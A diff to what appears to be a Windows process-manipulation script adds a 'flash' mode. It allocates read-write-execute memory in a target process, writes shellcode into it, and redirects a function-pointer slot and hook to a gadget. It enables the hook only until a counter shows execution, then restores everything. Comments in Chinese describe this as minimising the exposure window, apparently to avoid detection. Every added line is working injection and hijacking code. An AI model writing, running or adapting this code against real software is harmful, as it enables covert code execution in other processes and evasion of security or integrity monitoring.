@@ -207,6 +207,41 @@ elif CMD == 'call':
     else:
         print(f'[!] 5s 未执行（hook 没被调用？）counter={q(cp + 0x80)}')
 
+elif CMD == 'flash':
+    # arm-flash：arm -> 等计数上涨 -> 立即 disarm，暴露窗口最小化
+    import time as _t
+    gadget = find_gadget()
+    assert gadget, 'gadget 定位失败'
+    orig_slot = q(SLOT_VA)
+    orig_hook = q(L + 0x88)
+    orig_mask = b1(L + 0x7d)
+    orig_allow = b1(L + 0x7e)
+    code_page = k32.VirtualAllocEx(h, None, 0x1000, 0x3000, 0x40)
+    assert code_page, 'VirtualAllocEx fail'
+    sc = build_shellcode(code_page, BASE + SCHED_RVA)
+    wpm(code_page, sc)
+    wpm(code_page + 0x80, b'\x00' * 0x40)
+    wpq(SLOT_VA, code_page)
+    wpq(L + 0x88, gadget)
+    wpm(L + 0x7d, bytes([orig_mask | 1]))
+    wpm(L + 0x7e, b'\x01')
+    c0 = q(code_page + 0x80)
+    armed = _t.time()
+    grew = False
+    for i in range(20):
+        _t.sleep(0.25)
+        if q(code_page + 0x80) > c0:
+            grew = True
+            break
+    exposure = _t.time() - armed
+    # 立即还原
+    wpm(L + 0x7e, bytes([orig_allow]))
+    wpm(L + 0x7d, bytes([orig_mask]))
+    wpq(L + 0x88, orig_hook)
+    wpq(SLOT_VA, orig_slot)
+    print(f'[flash] 暴露 {exposure:.2f}s，计数 {q(code_page + 0x80) - c0} 次上涨={grew}')
+    print('[OK] 已还原全部四项')
+
 elif CMD == 'disarm':
     st = json.load(open(STATE))
     wpm(L + 0x7e, bytes([st['orig_allow']]))
